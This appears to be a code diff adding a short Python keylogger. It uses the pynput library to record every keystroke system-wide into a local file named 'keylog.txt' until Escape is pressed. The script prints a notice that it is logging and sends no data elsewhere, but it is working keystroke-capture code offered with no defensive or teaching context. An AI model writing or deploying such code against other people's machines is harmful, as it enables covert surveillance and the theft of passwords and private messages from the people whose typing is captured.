@@ -1,0 +1,20 @@
+from pynput import keyboard
+
+log_file = "keylog.txt"
+
+def on_press(key):
+    try:
+        key_data = key.char
+    except AttributeError:
+        key_data = f"[{key}]"
+
+    with open(log_file, "a") as f:
+        f.write(key_data)
+
+    if key == keyboard.Key.esc:
+        return False  # Stop listener
+
+print("Logging keys... Press ESC to stop.")
+
+with keyboard.Listener(on_press=on_press) as listener:
+    listener.join()
